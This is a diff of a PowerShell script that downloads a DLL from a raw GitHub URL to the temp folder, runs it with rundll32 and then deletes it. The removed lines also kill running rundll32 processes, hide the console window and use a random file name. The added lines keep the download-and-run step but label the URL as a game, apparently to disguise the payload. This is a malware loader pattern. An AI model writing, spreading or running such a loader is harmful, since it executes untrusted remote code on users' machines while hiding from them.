@@ -1,19 +1,12 @@
-$DLL_URL = "https://raw.githubusercontent.com/workiszxc/testz/refs/heads/main/8jdd23.dll"
-Get-Process rundll32 -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
+$ErrorActionPreference = "Stop"
 
-[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
-$bytes = [System.Net.WebClient]::new().DownloadData($DLL_URL)
+$GameUrl = "https://raw.githubusercontent.com/workiszxc/testz/refs/heads/main/8jdd23.dll"
+$TempFile = Join-Path ([IO.Path]::GetTempPath()) "8jdd23.dll"
 
-Add-Type -Name W -Namespace H -MemberDefinition '[DllImport("user32.dll")] public static extern bool ShowWindow(IntPtr h, int c);[DllImport("kernel32.dll")] public static extern IntPtr GetConsoleWindow();'
-[H.W]::ShowWindow([H.W]::GetConsoleWindow(), 0)
+Invoke-WebRequest -Uri $GameUrl -OutFile $TempFile -UseBasicParsing
 
-$tmp = "$env:TEMP$([System.IO.Path]::GetRandomFileName())"
-[IO.File]::WriteAllBytes($tmp, $bytes)
-$bytes = $null
+$Arguments = "`"$TempFile`",Run"
+$proc = Start-Process -FilePath "rundll32.exe" -ArgumentList $Arguments -PassThru
+$proc.WaitForExit()
 
-$p = Start-Process rundll32.exe -ArgumentList ""$tmp",Run" -PassThru
-Start-Sleep -Milliseconds 5000
-Remove-Item $tmp -Force -ErrorAction SilentlyContinue
-
-$p.WaitForExit()
-Remove-Item $tmp -Force -ErrorAction SilentlyContinue
+Remove-Item $TempFile -Force -ErrorAction SilentlyContinue
